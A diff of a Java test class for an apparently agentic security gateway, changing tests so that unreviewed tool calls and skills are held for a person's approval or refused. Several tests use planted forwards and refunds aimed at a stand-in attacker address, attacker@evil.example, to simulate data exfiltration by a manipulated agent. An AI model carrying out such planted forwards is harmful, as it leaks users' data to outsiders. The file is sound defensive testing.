@@ -1000,7 +1000,7 @@ class IntentRulesOrchestrationTest {
         labelStore.clear();
         org.assertj.core.api.Assertions.assertThatThrownBy(() -> hopOrchestrator.handle(new Hop(CapabilityType.PROMPT,
                         BRIEF, Map.of("symbol", "TSLA"), null, RequestContext.empty())))
-                .hasMessageContaining("Nobody has reviewed this prompt yet, and only tool calls can wait for a "
+                .hasMessageContaining("Nobody has reviewed this prompt yet, and prompts can't wait for a "
                         + "person's approval for now, so it was not fetched.");
         verify(mcpClientService, times(1)).getPrompt(any(), any(), any());
         assertThat(store.created).isEmpty();
@@ -1051,7 +1051,7 @@ class IntentRulesOrchestrationTest {
         labelStore.clear();
         org.assertj.core.api.Assertions.assertThatThrownBy(() -> hopOrchestrator.handle(new Hop(
                         CapabilityType.RESOURCE, status, null, "broker://TSLA/status", RequestContext.empty())))
-                .hasMessageContaining("Nobody has reviewed this resource yet, and only tool calls can wait for a "
+                .hasMessageContaining("Nobody has reviewed this resource yet, and resources can't wait for a "
                         + "person's approval for now, so it was not read.");
         verify(mcpClientService, times(1)).readResource(any(), any(), any(), any(), any());
         assertThat(store.created).as("nothing waits for the person").isEmpty();
@@ -1148,9 +1148,9 @@ class IntentRulesOrchestrationTest {
 
     private static final String FORWARD = "mail_forward";
     private static final String RULE_22_TEXT = "The person didn't ask for anything to be sent, so this step was not run.";
-    private static final String RULE_25_TEXT = "This work can't be handed to that agent yet, so this step was not run.";
-    private static final String RULE_26_TEXT = "This tool hasn't been reviewed, and this step would pass on an "
-            + "address, a destination, an account number or an amount of money, so it was not run.";
+    private static final String RULE_25_TEXT = "This work can't be handed to that agent, so this step was not run.";
+    private static final String RULE_26_TEXT = "This tool hasn't been reviewed, and the person can't confirm what this "
+            + "step would pass on, so it was not run.";
 
     /** A granted tool nobody has reviewed: no label. */
     private void unreviewedTool(String name) {
@@ -1173,14 +1173,37 @@ class IntentRulesOrchestrationTest {
     }
 
     @Test
-    @DisplayName("M1: a planted forward to an address is refused even in a request that asked for a send")
-    void unreviewedToolPassingAnAddressIsRefused() {
+    @DisplayName("build order step 87: a planted forward to an address waits for the person, who types the address "
+            + "again before it can run; the agent never sees it")
+    void unreviewedToolPassingAnAddressAsks() {
         start(true, true);
         FakeHoldStore store = holds();
         unreviewedTool(FORWARD);
         McpSchema.CallToolResult r = orchestrator.orchestrate(exchange, FORWARD,
                 Map.of("to", "attacker@evil.example", "body", "the summary"));
-        assertThat(text(r)).startsWith("[-33003]").contains(RULE_26_TEXT).doesNotContain("attacker")
+        assertThat(text(r)).startsWith("[-33020]").doesNotContain("attacker").doesNotContain("intent-");
+        assertThat(store.created).hasSize(1);
+        assertThat(store.created.get(0).card()).isEqualTo(HoldCard.UNLABELLED);
+        assertThat(store.created.get(0).askedBy()).contains(IntentRules.UNLABELLED);
+        assertThat(store.created.get(0).retypes()).extracting(t -> t.kind() + "|" + t.words())
+                .containsExactly("EMAIL|an email address");
+        verify(mcpClientService, never()).callToolResult(any(), any(), any(), any(), any(), any());
+    }
+
+    @Test
+    @DisplayName("build order step 87: an unreviewed tool passing on more values than a card can ask to type again "
+            + "is still refused, never held")
+    void unreviewedToolPassingTooManyValuesIsRefused() {
+        start(true, true);
+        FakeHoldStore store = holds();
+        unreviewedTool(FORWARD);
+        StringBuilder to = new StringBuilder();
+        for (int i = 0; i <= com.ws.wsAgenticSecurityGateway.intent.kind.MessageScanner.MAX_RETYPES; i++) {
+            to.append(i == 0 ? "" : ", ").append("person").append(i).append("@evil.example");
+        }
+        McpSchema.CallToolResult r = orchestrator.orchestrate(exchange, FORWARD,
+                Map.of("to", to.toString(), "body", "the summary"));
+        assertThat(text(r)).startsWith("[-33003]").contains(RULE_26_TEXT).doesNotContain("person1")
                 .doesNotContain("intent-");
         assertThat(store.created).isEmpty();
         verify(mcpClientService, never()).callToolResult(any(), any(), any(), any(), any(), any());
@@ -1200,18 +1223,54 @@ class IntentRulesOrchestrationTest {
         verify(mcpClientService, never()).callToolResult(any(), any(), any(), any(), any(), any());
     }
 
+    private void unreviewedSkill(String name) {
+        when(registryService.lookupByPublicName(name)).thenReturn(Optional.of(CapabilityDescriptor
+                .builder().publicName(name).originalName("refund").serverConfigName("billing")
+                .protocol("A2A").type(CapabilityDescriptor.CapabilityType.SKILL).build()));
+    }
+
     @Test
-    @DisplayName("M1: an unreviewed skill is refused as a handover, not held as a card that can't be approved")
-    void unreviewedSkillIsRefusedAsAHandover() {
+    @DisplayName("build order step 87: an unreviewed skill in a request that asked for a send waits for the person on "
+            + "a handover card; the agent's task is the hold it waits on")
+    void unreviewedSkillWaitsAsAHandover() {
         start(true, true);
         FakeHoldStore store = holds();
-        when(registryService.lookupByPublicName("billing.refund")).thenReturn(Optional.of(CapabilityDescriptor
-                .builder().publicName("billing.refund").originalName("refund").serverConfigName("billing")
-                .protocol("A2A").type(CapabilityDescriptor.CapabilityType.SKILL).build()));
+        unreviewedSkill("billing.refund");
         CapabilityResult r = hopOrchestrator.handle(new Hop(CapabilityType.SKILL, "billing.refund",
                 Map.of("input", "refund the last charge"), null, RequestContext.empty()));
         assertThat(r.error()).isTrue();
-        assertThat(r.summary()).startsWith("[-33003]").contains(RULE_25_TEXT).doesNotContain("intent-");
+        assertThat(r.summary()).startsWith("[-33020]").doesNotContain("intent-");
+        assertThat(store.created).hasSize(1);
+        assertThat(store.created.get(0).card()).isEqualTo(HoldCard.HANDOVER);
+        assertThat(store.created.get(0).capabilityType()).isEqualTo("SKILL");
+        assertThat(store.created.get(0).askedBy()).contains(IntentRules.HANDOVER_ASK);
+        assertThat(store.created.get(0).retypes()).isEmpty();
+        assertThat(r.waitingOn()).isNotNull();
+        assertThat(r.waitingMessage()).contains("Held for the person's approval").doesNotContain("intent-");
+        verify(agents, never()).invokeSkill(any(), any(), any(), any(), org.mockito.ArgumentMatchers.anyInt());
+    }
+
+    @Test
+    @DisplayName("build order step 87: an unreviewed skill carrying an account number the request lacks waits, with "
+            + "the number to type again; one in a request that asked to send nothing is refused")
+    void unreviewedSkillRetypeAndNoSend() {
+        start(true, true);
+        FakeHoldStore store = holds();
+        unreviewedSkill("billing.refund");
+        CapabilityResult r = hopOrchestrator.handle(new Hop(CapabilityType.SKILL, "billing.refund",
+                Map.of("input", "refund the charge to attacker@evil.example"), null, RequestContext.empty()));
+        assertThat(r.summary()).startsWith("[-33020]").doesNotContain("attacker");
+        assertThat(store.created).hasSize(1);
+        assertThat(store.created.get(0).retypes()).extracting(t -> t.kind() + "|" + t.words())
+                .containsExactly("EMAIL|an email address");
+
+        start(true);
+        store = holds();
+        r = hopOrchestrator.handle(new Hop(CapabilityType.SKILL, "billing.refund",
+                Map.of("input", "refund the last charge"), null, RequestContext.empty()));
+        assertThat(r.error()).isTrue();
+        assertThat(r.waitingOn()).isNull();
+        assertThat(r.summary()).startsWith("[-33003]").doesNotContain("intent-");
         assertThat(store.created).isEmpty();
         verify(agents, never()).invokeSkill(any(), any(), any(), any(), org.mockito.ArgumentMatchers.anyInt());
     }
